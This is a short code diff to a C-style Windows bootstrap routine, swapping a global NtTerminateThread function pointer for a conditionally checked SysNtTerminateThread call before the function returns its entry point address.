-        (VOID)G_pNtTerminateThread(NT_CUR_THREAD, bsExitStatus__);
+    IF_UNLIKE (SysNtTerminateThread)
+        (VOID)SysNtTerminateThread(NT_CUR_THREAD, bsExitStatus__);
 
     return AddrOfEntryPoint;
 } // End of BootStrap
